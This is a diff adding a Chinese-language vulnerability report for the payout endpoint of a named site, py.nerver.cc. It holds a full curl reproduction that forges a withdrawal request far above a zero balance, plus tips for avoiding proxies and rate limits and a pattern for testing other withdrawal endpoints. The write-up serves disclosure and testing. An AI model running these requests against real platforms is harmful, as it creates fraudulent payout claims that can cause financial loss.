@@ -1,0 +1,108 @@
+# py.nerver.cc /api/settlement/payout 金额上限校验缺失（提现单伪造）
+
+## 0. 结论与适用面
+
+`POST /api/settlement/payout` 对 `amount_cents` 只做**下限门槛**判断（≥¥100），
+不校验该账号的 `payable_cents` / 可用余额上限，也不按申请金额冻结订单或余额。
+
+结果：余额与可结算额均为 0 的普通 member，可以创建任意大金额的提现单，
+记录以 `status=pending`、`amount_cents=<超大值>`、`locked_orders=0` 持久化，
+直接进入后台人工审核 / 打款队列。
+
+危害形态 = **提现单伪造（进入审核队列）**，不是直接入金；
+审核侧若只核 status 与门槛而不复核 payable_cents，即形成资金损失面。
+
+同类形态（同族判据可复用）：凡是「提现/出款申请」接口，先做三条对照——
+下限命中、上限命中、落库复核。缺上限报错即命中本模式。
+
+## 1. 前置条件
+
+- 目标可达：`https://py.nerver.cc`（Caddy HTTP/2），必须 `--noproxy '*'` 直连；
+  走本地/平台 mitm 代理会改写响应长度与文案，是本类验证最常见的假阴性来源。
+- 一个自注册普通 member 账号：`POST /api/register` 仅需 username+password
+  （challenge-config 为 turnstile `test_validate` control），登录态为 Cookie `nv_session`。
+- 该账号无任何可结算收入：`GET /api/settlement/orders` 中 `payable_cents=0`
+  （这是"超额"的比较基线，必须先取）。
+- 收款方式一律使用不可路由占位（如 `probe_invalid`），不提交任何真实账号。
+
+## 2. 复现步骤（curl，逐发串行 ≥1.6s）
+
+```bash
+H='https://py.nerver.cc'
+J='Content-Type: application/json'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36'
+
+# 1) 登录拿会话（账号需自建）
+curl -sS -k --noproxy '*' -A "$UA" -c ck.txt -D login.hdr \
+  -H "$J" -X POST "$H/api/login" \
+  -d '{"username":"<SELF_REG_USER>","password":"<REDACTED>"}'
+# 期望 200：{"user":{"id":"<UUID>","role":"member","balance_cents":0,"frozen_balance_cents":0,"available_balance_cents":0}}
+# 响应 set-cookie: nv_session=...
+
+# 2) 余额基线（证明可用余额为 0）
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" "$H/api/me"
+
+# 3) 可结算额基线（合法提现上限 = 0）
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" "$H/api/settlement/orders"
+# 期望：{"orders":[],"total":0,"summary":{"payable_orders":0,"payable_cents":0,"unsettled_cents":0,"sold":0}}
+
+# 4) 阴性对照：下限门槛在位（证明服务端确实解析了 amount_cents）
+for a in -100 0 1; do
+  curl -sS -k --noproxy '*' -b ck.txt -A "$UA" -H "$J" -X POST "$H/api/settlement/payout" \
+    -d "{\"method\":\"probe_invalid\",\"amount_cents\":$a,\"memo\":\"zz_probe\"}" \
+    -w ' <- %{http_code}\n'
+done
+# 期望三发均 400 / 42B：{"error":"未达到申请门槛 ¥100.00"}
+
+# 5) 正试：上限校验缺位
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" -H "$J" -X POST "$H/api/settlement/payout" \
+  -d '{"method":"probe_invalid","amount_cents":2147483647,"memo":"zz_probe"}' \
+  -w ' <- %{http_code}\n'
+# 期望 200 / 52B：{"payout_id":"<UUID>"}
+
+# 6) 落库复核（关键判据，不看单次回显）
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" "$H/api/settlement/payouts"
+# 期望：payouts[0] = {"id":"<上一步 payout_id>","amount_cents":2147483647,
+#        "locked_orders":0,"status":"pending","method":"wechat","proof_image_url":null}
+
+# 7) 副作用对照：余额未变、无资金流水（危害形态判定）
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" "$H/api/me"
+curl -sS -k --noproxy '*' -b ck.txt -A "$UA" "$H/api/funds/ledger?page=1&page_size=20"
+# 期望：balance_cents / frozen_balance_cents 仍 0；ledger {"entries":[],"total":0}
+
+# 8) 鉴权对照（排除「全站无鉴权」误判）
+curl -sS -k --noproxy '*' -A "$UA" -w ' <- %{http_code}\n' "$H/api/settlement/orders"
+# 期望 401 / 24B：{"error":"unauthorized"}
+```
+
+## 3. 判据（四选一即成立）
+
+1. `amount_cents` 远超 `payable_cents`（本例 0）仍返回 200 且给出 `payout_id`；
+2. `GET /api/settlement/payouts` 能查到该 id，且 `amount_cents` 与提交值一致、`status=pending`；
+3. `locked_orders=0`（未按金额锁定任何订单，说明金额校验与冻结逻辑脱钩）；
+4. 余额/流水无变化但单据已进队列——此时危害定性为"提现单伪造"，不要写成"入金成功"。
+
+## 4. 失败时的常见原因
+
+- **走了代理**：响应长度/中文文案被改写，400 文案对不上——务必 `--noproxy '*'`。
+- **拿 400 就当不存在**：需要区分文案。`未达到申请门槛 ¥100.00` = 下限门；
+  若出现「超出可结算金额」类文案则本漏洞不成立（说明上限校验在位）。
+- **没有先取 payable_cents 基线**：账户若真有可结算收入，超大金额可能只是合法申请，
+  必须自证 payable_cents=0 才能证明是超额建单。
+- **只打一次 payout 就下结论**：间隔过密可能触发限速/风控；串行 ≥1.6s，
+  且以 `/api/settlement/payouts` 的落库结果为准。
+- **误判服务端完全不校验**：必须保留 amount_cents=1 的 400 对照，否则无法区分
+  「完全不解析」与「只校验下限」。
+- **金额上限类型问题**：`2147483647` 是 32 位有符号上限，服务端以 cents 存储，
+  约合 ¥21,474,836.47；若换成更大值被 400/500，回退到该边界值重试即可。
+- **account/method 被改造**：服务端会把 `method` 改写为 `wechat`，这是正常的；
+  只可提交不可路由占位，不得提交真实收款账号。
+
+## 5. 已同步做的阴性对照（避免重复踩）
+
+- `POST /api/funds/relay-transfer` 对 `amount_cents` 有双向校验：
+  `-1` / `-100` 均 400 / 56B `{"error":"单笔金额需在 ¥1.00 - ¥1000.00 之间"}`，
+  **负数反向入金不成立**，`/api/me` 余额不变。
+- 三个结算端点在无 Cookie 时返回 401 `{"error":"unauthorized"}`，鉴权在位；
+  缺陷精确定位在 `payout` 的金额上限校验缺位，不是鉴权问题。
+- 本次未提交真实收款账号、未走资金下发链路、未导出数据、未触碰第三方系统。
